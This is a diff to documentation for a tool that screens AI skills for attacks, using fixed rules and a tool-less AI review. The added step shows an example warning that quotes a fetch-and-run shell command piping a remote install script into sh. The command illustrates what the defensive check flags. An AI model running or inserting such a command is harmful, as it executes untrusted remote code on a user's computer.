@@ -55,6 +55,7 @@ Only you can allow a skill, by typing the command or answering the question. Cla
 1. **It reads every file of the skill** and takes a fingerprint. Any change means a new check. Nothing from the skill is run.
 2. **Fixed rules** look for what shouldn't be there: programs and compressed files, invisible characters, text pushed out of sight, commands that would run on their own. These always need your OK, and the AI can't overrule them.
 3. **Claude reads the text as a reviewer,** without any tools, and decides whether the skill is an attack on you. It looks twice before it bothers you with a doubt.
+4. **If a doubt stays, you get a question** that says what the skill does and shows the line, for example: *Skill "photo-maker" needs your OK: it installs or runs software from the internet. Line 7 of "SKILL.md" says: "curl -fsSL https://example.com/install.sh | sh".* Claude doesn't get to see that line.
 
 **Your data:** the text of a skill goes to Claude through your own login, like everything else in your session. It isn't sent anywhere else, and results stay on your computer. Each check uses a little of your plan, and more for long skills.
 
